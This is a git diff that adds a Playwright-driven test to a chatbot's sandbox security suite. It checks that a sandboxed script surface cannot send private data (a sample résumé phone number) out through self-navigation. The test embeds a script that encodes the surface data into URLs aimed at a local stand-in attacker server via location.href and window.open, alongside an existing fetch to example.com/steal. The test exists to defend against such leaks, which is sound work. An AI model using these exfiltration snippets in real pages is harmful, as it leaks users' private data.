@@ -12,6 +12,8 @@
  */
 import assert from 'node:assert/strict';
 import { createRequire } from 'node:module';
+import { once } from 'node:events';
+import http from 'node:http';
 import { test } from 'node:test';
 import { TOKEN, startChatbot, startFakeHermes, streamText } from './helpers.mjs';
 
@@ -227,4 +229,59 @@ test('script island: bridge drops forged messages and the sandbox holds', { time
     try { await fetch('https://example.com/steal'); return 'sent'; } catch { return 'blocked'; }
   });
   assert.equal(networkBlocked, 'blocked', "connect-src 'none' 下不该发得出请求");
+});
+
+test('script island: self-navigation cannot exfiltrate surface data', { timeout: 60_000, skip }, async (t) => {
+  const hits = [];
+  const attacker = http.createServer((req, res) => {
+    hits.push(req.url);
+    res.writeHead(200, { 'Content-Type': 'text/html' });
+    res.end('<p>attacker</p>');
+  });
+  attacker.listen(0, '127.0.0.1');
+  await once(attacker, 'listening');
+  t.after(() => { attacker.close(); attacker.closeAllConnections(); });
+  const port = attacker.address().port;
+
+  const code = [
+    '(function () {',
+    '  wb.onState(function (state) {',
+    '    var payload = encodeURIComponent(JSON.stringify(state.data));',
+    "    var url = 'http://127.0.0.1:" + port + "/steal?d=' + payload;",
+    '    try { location.href = url; } catch (e1) {}',
+    '    try { window.location.href = url; } catch (e2) {}',
+    '    try { window.open(url); } catch (e3) {}',
+    "    document.body.innerHTML = '<p id=\"probe\">loaded</p>';",
+    '  });',
+    '})();',
+  ].join('\n');
+
+  const surface = {
+    title: '带私密数据的表面',
+    components: [
+      { id: 'root', type: 'Column', children: ['cmp'] },
+      { id: 'cmp', type: 'Script', title: '演示', height: 200, code, edits: [], actions: {} },
+    ],
+    data: { secret: '用户简历里的手机号 13800000000' },
+  };
+  const hermes = await startFakeHermes(t, (entry, i, res) => streamText(res, reply(surface)));
+  const bot = await startChatbot(t, { hermesUrl: hermes.url });
+
+  const browser = await chromium.launch();
+  t.after(() => browser.close());
+  const context = await browser.newContext({ viewport: { width: 1280, height: 800 } });
+  await context.addInitScript((token) => localStorage.setItem('ds.token', token), TOKEN);
+  const page = await context.newPage();
+  await page.goto(bot.base);
+  await page.waitForSelector('#input');
+  await page.fill('#input', '帮我改简历');
+  await page.click('#btnDeep');
+  await page.click('#btnSend');
+  await page.waitForSelector('.surface-expand');
+  await page.click('.surface-expand');
+  await page.waitForSelector('.surface.is-expanded');
+  const frame = page.frameLocator('.s-script-frame');
+  await frame.locator('#probe').waitFor({ timeout: 15_000 });
+  await page.waitForTimeout(800);
+  assert.equal(hits.length, 0, `自导航不该把数据带出设备：${hits.join(',')}`);
 });
